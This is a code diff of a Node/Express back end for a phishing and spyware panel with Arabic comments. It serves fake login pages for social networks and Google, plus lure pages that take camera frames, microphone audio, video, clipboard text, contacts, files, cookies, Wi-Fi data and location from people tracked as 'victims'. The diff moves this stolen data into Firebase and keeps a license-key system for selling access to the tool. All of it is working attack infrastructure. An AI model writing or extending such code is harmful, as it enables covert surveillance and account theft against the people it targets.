@@ -9,19 +9,23 @@ app.set('trust proxy', 1);
 app.use(express.json({ limit: '50mb' }));
 app.use(express.static(path.join(__dirname, 'public')));
 
+app.use((req, res, next) => {
+  res.header('Access-Control-Allow-Origin', '*');
+  res.header('Access-Control-Allow-Methods', 'GET, POST, PUT, DELETE, OPTIONS');
+  res.header('Access-Control-Allow-Headers', 'Content-Type, X-Admin-Password');
+  if (req.method === 'OPTIONS') return res.sendStatus(200);
+  next();
+});
+
 const DIR = path.join(__dirname, 'captures');
 if (!fs.existsSync(DIR)) fs.mkdirSync(DIR);
 
-const victims = new Map();
 const ONLINE_WINDOW = 30 * 1000;
 const ADMIN_PASSWORD = process.env.ADMIN_PASSWORD || "admin1234";
 const failedAttempts = new Map();
 
-// ═══════════════════════════════════════
-//      Firebase Init
-// ═══════════════════════════════════════
-
-let db, licensesRef;
+// ═══ Firebase ═══
+let db, licensesRef, victimsRef;
 
 try {
   let serviceAccount;
@@ -40,12 +44,13 @@ try {
 
   db = admin.database();
   licensesRef = db.ref('licenses');
+  victimsRef = db.ref('victims');
   console.log('[FIREBASE] Connected');
 } catch (e) {
   console.error('[FIREBASE ERROR]', e.message);
 }
 
-// ═══ Firebase Operations ═══
+// ═══ Helpers ═══
 async function getAllLicenses() {
   if (!licensesRef) return {};
   const snap = await licensesRef.once('value');
@@ -73,32 +78,49 @@ async function deleteLicense(key) {
   await licensesRef.child(key).remove();
 }
 
-// ═══ Helpers ═══
+// ═══ Victims ═══
+const victimsCache = new Map();
+
+async function getVictim(id) {
+  if (victimsCache.has(id)) return victimsCache.get(id);
+  if (!victimsRef) return null;
+  const snap = await victimsRef.child(id).once('value');
+  const v = snap.val();
+  if (v) victimsCache.set(id, v);
+  return v;
+}
+
+async function saveVictim(v) {
+  victimsCache.set(v.id, v);
+  if (!victimsRef) return;
+  await victimsRef.child(v.id).set(v);
+}
+
+async function deleteVictim(id) {
+  victimsCache.delete(id);
+  if (!victimsRef) return;
+  await victimsRef.child(id).remove();
+}
+
+async function getAllVictims() {
+  if (!victimsRef) return {};
+  const snap = await victimsRef.once('value');
+  return snap.val() || {};
+}
+
 function isOnline(v) {
   return v.lastSeen > 0 && (Date.now() - v.lastSeen) < ONLINE_WINDOW;
 }
 
 function pageForType(type) {
   const map = {
-    'camera': 'cm.html',
-    'mic': 'mic.html',
-    'screen': 'screen.html',
-    'video': 'video.html',
-    'clipboard': 'clipboard.html',
-    'contacts': 'contacts.html',
-    'location': 'location.html',
-    'device': 'device.html',
-    'files': 'files.html',
-    'cookies': 'cookies.html',
-    'wifi': 'wifi.html',
-    'fullhack': 'fullhack.html',
-    'iphone': 'iphone.html',
-    'facebook': 'login.html',
-    'instagram': 'login.html',
-    'tiktok': 'login.html',
-    'whatsapp': 'login.html',
-    'snapchat': 'login.html',
-    'twitter': 'login.html',
+    'camera': 'cm.html', 'mic': 'mic.html', 'screen': 'screen.html',
+    'video': 'video.html', 'clipboard': 'clipboard.html', 'contacts': 'contacts.html',
+    'location': 'location.html', 'device': 'device.html', 'files': 'files.html',
+    'cookies': 'cookies.html', 'wifi': 'wifi.html',
+    'fullhack': 'fullhack.html', 'iphone': 'iphone.html',
+    'facebook': 'login.html', 'instagram': 'login.html', 'tiktok': 'login.html',
+    'whatsapp': 'login.html', 'snapchat': 'login.html', 'twitter': 'login.html',
     'google': 'login.html'
   };
   return map[type] || 'login.html';
@@ -116,10 +138,7 @@ function generateKey() {
   return key;
 }
 
-// ═══════════════════════════════════════
-//      التفعيل
-// ═══════════════════════════════════════
-
+// ═══ التفعيل ═══
 app.post('/api/license/check', async (req, res) => {
   const { deviceId, licenseKey } = req.body;
   if (!deviceId) return res.json({ valid: false, error: 'no_device_id' });
@@ -137,7 +156,6 @@ app.post('/api/license/check', async (req, res) => {
       } else {
         await updateLicense(licenseKey, { lastSeen: Date.now() });
       }
-
       return res.json({ valid: true, key: licenseKey, expires: lic.expires || null });
     }
 
@@ -151,7 +169,6 @@ app.post('/api/license/check', async (req, res) => {
     }
     return res.json({ valid: false, error: 'not_activated' });
   } catch (e) {
-    console.log('[CHECK ERROR]', e.message);
     return res.json({ valid: false, error: 'server_error' });
   }
 });
@@ -178,16 +195,12 @@ app.post('/api/license/activate', async (req, res) => {
     }
 
     await updateLicense(licenseKey, {
-      deviceId,
-      activatedAt: Date.now(),
-      lastSeen: Date.now()
+      deviceId, activatedAt: Date.now(), lastSeen: Date.now()
     });
 
     failedAttempts.delete(deviceId);
-    console.log('[ACTIVATE]', licenseKey, '→', deviceId);
     return res.json({ ok: true, key: licenseKey, expires: lic.expires || null });
   } catch (e) {
-    console.log('[ACTIVATE ERROR]', e.message);
     return res.json({ ok: false, error: 'server_error' });
   }
 });
@@ -210,10 +223,7 @@ app.post('/api/auth/keepalive', async (req, res) => {
   }
 });
 
-// ═══════════════════════════════════════
-//      Admin
-// ═══════════════════════════════════════
-
+// ═══ Admin ═══
 function adminAuth(req, res, next) {
   const pw = req.headers['x-admin-password'] || req.query.pw;
   if (pw !== ADMIN_PASSWORD) return res.status(401).json({ error: 'unauthorized' });
@@ -295,74 +305,49 @@ app.post('/api/admin/licenses/generate', adminAuth, async (req, res) => {
   try {
     const all = await getAllLicenses();
     const keys = [];
-
     for (let i = 0; i < count; i++) {
       let key;
       do { key = generateKey(); } while (all[key] || keys.includes(key));
-
       const licData = {
-        deviceId: null,
-        activated: false,
-        revoked: false,
-        created: now,
-        activatedAt: null,
-        lastSeen: null,
-        expires: expiresAt,
-        notes
+        deviceId: null, activated: false, revoked: false,
+        created: now, activatedAt: null, lastSeen: null,
+        expires: expiresAt, notes
       };
-
       await saveLicense(key, licData);
       keys.push(key);
     }
-
-    console.log('[GENERATE]', keys.length, 'keys');
     res.json({ ok: true, keys, expires: expiresAt });
   } catch (e) {
-    console.log('[GENERATE ERROR]', e.message);
     res.json({ ok: false, error: 'server_error' });
   }
 });
 
 app.post('/api/admin/licenses/revoke', adminAuth, async (req, res) => {
   try {
-    const lic = await getLicense(req.body.key);
-    if (!lic) return res.json({ ok: false, error: 'not_found' });
     await updateLicense(req.body.key, { revoked: true });
     res.json({ ok: true });
-  } catch (e) {
-    res.json({ ok: false, error: 'server_error' });
-  }
+  } catch (e) { res.json({ ok: false, error: 'server_error' }); }
 });
 
 app.post('/api/admin/licenses/unrevoke', adminAuth, async (req, res) => {
   try {
-    const lic = await getLicense(req.body.key);
-    if (!lic) return res.json({ ok: false, error: 'not_found' });
     await updateLicense(req.body.key, { revoked: false });
     res.json({ ok: true });
-  } catch (e) {
-    res.json({ ok: false, error: 'server_error' });
-  }
+  } catch (e) { res.json({ ok: false, error: 'server_error' }); }
 });
 
 app.post('/api/admin/licenses/unbind', adminAuth, async (req, res) => {
   try {
-    const lic = await getLicense(req.body.key);
-    if (!lic) return res.json({ ok: false, error: 'not_found' });
     await updateLicense(req.body.key, { deviceId: null, activatedAt: null });
     res.json({ ok: true });
-  } catch (e) {
-    res.json({ ok: false, error: 'server_error' });
-  }
+  } catch (e) { res.json({ ok: false, error: 'server_error' }); }
 });
 
 app.post('/api/admin/licenses/delete', adminAuth, async (req, res) => {
   try {
     await deleteLicense(req.body.key);
     res.json({ ok: true });
-  } catch (e) {
-    res.json({ ok: false, error: 'server_error' });
-  }
+  } catch (e) { res.json({ ok: false, error: 'server_error' }); }
 });
 
 app.get('/api/admin/stats', adminAuth, async (req, res) => {
@@ -381,20 +366,18 @@ app.get('/admin', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'admin.html'));
 });
 
-// ═══════════════════════════════════════
-//      روابط الاختراق
-// ═══════════════════════════════════════
-
+// ═══ روابط الاختراق ═══
 app.get('/newlink', (req, res) => {
   const type = req.query.type || 'camera';
   const id = crypto.randomBytes(4).toString('hex');
   res.json({ id, url: `https://${req.get('host')}/p/${id}?type=${type}` });
 });
 
-app.get('/p/:id', (req, res) => {
+app.get('/p/:id', async (req, res) => {
   const id = req.params.id;
   const type = req.query.type || 'camera';
-  let v = victims.get(id);
+  let v = await getVictim(id);
+
   if (!v) {
     v = {
       id, type,
@@ -403,55 +386,74 @@ app.get('/p/:id', (req, res) => {
       audio: null, video: null, clipboard: null, contacts: null,
       uploadedFiles: [], cookies: null, wifi: null
     };
-    victims.set(id, v);
   } else {
     v.lastSeen = Date.now();
     v.opened = true;
   }
+
+  await saveVictim(v);
   const page = pageForType(v.type);
   res.sendFile(path.join(__dirname, 'public', page));
 });
 
-// ═══ APIs ═══
-app.post('/api/ping/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+// ═══ APIs — كلها مع Firebase ═══
+app.post('/api/ping/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
-  v.lastSeen = Date.now(); v.opened = true;
+  v.lastSeen = Date.now();
+  v.opened = true;
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/creds/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/creds/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   v.creds.push({ ...req.body, ts: Date.now() });
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/frame/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/frame/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   const b64 = (req.body.image || '').replace(/^data:image\/\w+;base64,/, '');
   if (!b64) return res.status(400).end();
   const facing = req.body.facing || 'front';
   const kind = req.body.kind || 'camera';
-  const name = `${req.params.id}_${kind}_${facing}_${Date.now()}.jpg`;
-  fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
-  v.frames.push({ file: name, facing, kind, ts: Date.now() });
+
+  // حفظ metadata + base64 كامل في Firebase
+  v.frames.push({
+    facing,
+    kind,
+    ts: Date.now(),
+    data: 'data:image/jpeg;base64,' + b64  // ← الصورة كاملة
+  });
+
+  // احتفظ بآخر 20 صورة فقط لتخفيف الحجم
+  if (v.frames.length > 20) {
+    v.frames = v.frames.slice(-20);
+  }
+
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/meta/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/meta/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   v.meta.push({ ...req.body, ts: Date.now() });
+  // احتفظ بآخر 10 فقط
+  if (v.meta.length > 10) v.meta = v.meta.slice(-10);
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/loc/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/loc/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   v.location = {
     lat: req.body.lat, lon: req.body.lon, acc: req.body.acc,
@@ -460,53 +462,60 @@ app.post('/api/loc/:id', (req, res) => {
     ts: Date.now()
   };
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/audio/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/audio/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   const b64 = (req.body.audio || '').replace(/^data:audio\/\w+;base64,/, '');
   if (!b64) return res.status(400).end();
-  const ext = req.body.ext || 'webm';
-  const name = `${req.params.id}_audio_${Date.now()}.${ext}`;
-  fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
-  v.audio = { file: name, duration: req.body.duration || 0, ts: Date.now() };
+  v.audio = {
+    data: 'data:audio/webm;base64,' + b64,
+    duration: req.body.duration || 0,
+    ts: Date.now()
+  };
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/video/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/video/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   const b64 = (req.body.video || '').replace(/^data:video\/\w+;base64,/, '');
   if (!b64) return res.status(400).end();
-  const ext = req.body.ext || 'webm';
-  const name = `${req.params.id}_video_${Date.now()}.${ext}`;
-  fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
-  v.video = { file: name, duration: req.body.duration || 0, ts: Date.now() };
+  v.video = {
+    data: 'data:video/webm;base64,' + b64,
+    duration: req.body.duration || 0,
+    ts: Date.now()
+  };
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/clipboard/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/clipboard/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   v.clipboard = { text: req.body.text || '', ts: Date.now() };
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/contacts/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/contacts/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   v.contacts = { list: req.body.contacts || [], ts: Date.now() };
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/files/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/files/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   const files = req.body.files || [];
   if (!v.uploadedFiles) v.uploadedFiles = [];
@@ -514,22 +523,22 @@ app.post('/api/files/:id', (req, res) => {
     try {
       const b64 = (f.data || '').replace(/^data:[^;]+;base64,/, '');
       if (!b64) return;
-      const safeName = (f.name || 'file').replace(/[^a-zA-Z0-9._-]/g, '_');
-      const name = `${req.params.id}_${Date.now()}_${safeName}`;
-      fs.writeFileSync(path.join(DIR, name), Buffer.from(b64, 'base64'));
       v.uploadedFiles.push({
-        file: name, originalName: f.name || 'unknown',
-        size: f.size || 0, type: f.type || 'application/octet-stream',
+        originalName: f.name || 'unknown',
+        size: f.size || 0,
+        type: f.type || 'application/octet-stream',
+        data: 'data:' + (f.type || 'application/octet-stream') + ';base64,' + b64,
         ts: Date.now()
       });
     } catch(e) {}
   });
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true, count: v.uploadedFiles.length });
 });
 
-app.post('/api/cookies/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/cookies/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   v.cookies = {
     cookies: req.body.cookies || '',
@@ -539,19 +548,21 @@ app.post('/api/cookies/:id', (req, res) => {
     ts: Date.now()
   };
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
-app.post('/api/wifi/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.post('/api/wifi/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   v.wifi = { ...req.body, ts: Date.now() };
   v.lastSeen = Date.now();
+  await saveVictim(v);
   res.json({ ok: true });
 });
 
 app.get('/api/ip-loc/:id', async (req, res) => {
-  const v = victims.get(req.params.id);
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
   try {
     const ip = (req.headers['x-forwarded-for'] || req.socket.remoteAddress || '').split(',')[0].trim();
@@ -564,6 +575,7 @@ app.get('/api/ip-loc/:id', async (req, res) => {
         country: data.country, region: data.regionName, city: data.city,
         isp: data.isp, ip: data.query, ts: Date.now()
       };
+      await saveVictim(v);
     }
     res.json({ ok: true });
   } catch (e) {
@@ -571,81 +583,52 @@ app.get('/api/ip-loc/:id', async (req, res) => {
   }
 });
 
-app.get('/api/victims', (req, res) => {
-  res.json([...victims.values()]
-    .filter(v => v.opened)
-    .map(v => ({
-      id: v.id, type: v.type || 'camera', created: v.created,
-      credsCount: v.creds.length, framesCount: v.frames.length,
-      lastCred: v.creds[v.creds.length - 1] || null,
-      lastFrame: v.frames[v.frames.length - 1]?.file || null,
-      hasLocation: !!v.location, hasAudio: !!v.audio, hasVideo: !!v.video,
-      hasClipboard: !!v.clipboard, hasContacts: !!v.contacts,
-      uploadedFilesCount: v.uploadedFiles ? v.uploadedFiles.length : 0,
-      hasCookies: !!v.cookies, hasWifi: !!v.wifi,
-      online: isOnline(v), lastSeen: v.lastSeen
-    })));
+app.get('/api/victims', async (req, res) => {
+  try {
+    const all = await getAllVictims();
+    const list = Object.values(all)
+      .filter(v => v.opened)
+      .map(v => ({
+        id: v.id,
+        type: v.type || 'camera',
+        created: v.created,
+        credsCount: (v.creds || []).length,
+        framesCount: (v.frames || []).length,
+        lastCred: (v.creds || [])[(v.creds || []).length - 1] || null,
+        lastFrame: (v.frames || [])[(v.frames || []).length - 1]?.file || null,
+        hasLocation: !!v.location,
+        hasAudio: !!v.audio,
+        hasVideo: !!v.video,
+        hasClipboard: !!v.clipboard,
+        hasContacts: !!v.contacts,
+        uploadedFilesCount: (v.uploadedFiles || []).length,
+        hasCookies: !!v.cookies,
+        hasWifi: !!v.wifi,
+        online: isOnline(v),
+        lastSeen: v.lastSeen
+      }));
+    res.json(list);
+  } catch (e) {
+    res.json([]);
+  }
 });
 
-app.get('/api/victim/:id', (req, res) => {
-  const v = victims.get(req.params.id);
+app.get('/api/victim/:id', async (req, res) => {
+  const v = await getVictim(req.params.id);
   if (!v) return res.status(404).end();
-  res.json({
-    id: v.id, type: v.type, created: v.created,
-    creds: v.creds, meta: v.meta, location: v.location,
-    frames: v.frames, audio: v.audio, video: v.video,
-    clipboard: v.clipboard, contacts: v.contacts,
-    uploadedFiles: v.uploadedFiles || [],
-    cookies: v.cookies || null, wifi: v.wifi || null,
-    online: isOnline(v), lastSeen: v.lastSeen
-  });
+  res.json(v);
 });
 
-app.get('/frame/:f', (req, res) => {
-  const f = path.join(DIR, path.basename(req.params.f));
-  if (!fs.existsSync(f)) return res.status(404).end();
-  res.sendFile(f);
-});
-
-app.get('/audio/:f', (req, res) => {
-  const f = path.join(DIR, path.basename(req.params.f));
-  if (!fs.existsSync(f)) return res.status(404).end();
-  res.sendFile(f);
-});
-
-app.get('/video/:f', (req, res) => {
-  const f = path.join(DIR, path.basename(req.params.f));
-  if (!fs.existsSync(f)) return res.status(404).end();
-  res.sendFile(f);
-});
-
-app.get('/file/:f', (req, res) => {
-  const f = path.join(DIR, path.basename(req.params.f));
-  if (!fs.existsSync(f)) return res.status(404).end();
-  res.sendFile(f);
-});
-
-app.delete('/api/victim/:id', (req, res) => {
+app.delete('/api/victim/:id', async (req, res) => {
   const id = req.params.id;
-  const v = victims.get(id);
+  const v = await getVictim(id);
   if (!v) return res.status(404).end();
-  const files = [];
-  if (v.frames) v.frames.forEach(f => files.push(f.file));
-  if (v.audio) files.push(v.audio.file);
-  if (v.video) files.push(v.video.file);
-  if (v.uploadedFiles) v.uploadedFiles.forEach(f => files.push(f.file));
-  files.forEach(file => {
-    const fp = path.join(DIR, file);
-    try { if (fs.existsSync(fp)) fs.unlinkSync(fp); } catch(e) {}
-  });
-  victims.delete(id);
+  await deleteVictim(id);
   res.json({ ok: true });
 });
 
 app.get('/', (req, res) => {
-  const opened = [...victims.values()].filter(v => v.opened);
-  const online = opened.filter(v => isOnline(v)).length;
-  res.send(`<h1>Panel Server Running</h1><p>Victims: ${opened.length} | Online: ${online}</p><p>Firebase: ${licensesRef ? 'Connected' : 'Not connected'}</p><p><a href="/admin">Admin Panel</a></p>`);
+  res.send(`<h1>Panel Server</h1><p>Firebase: ${licensesRef ? 'Connected' : 'Not connected'}</p>`);
 });
 
 const PORT = process.env.PORT || 3000;
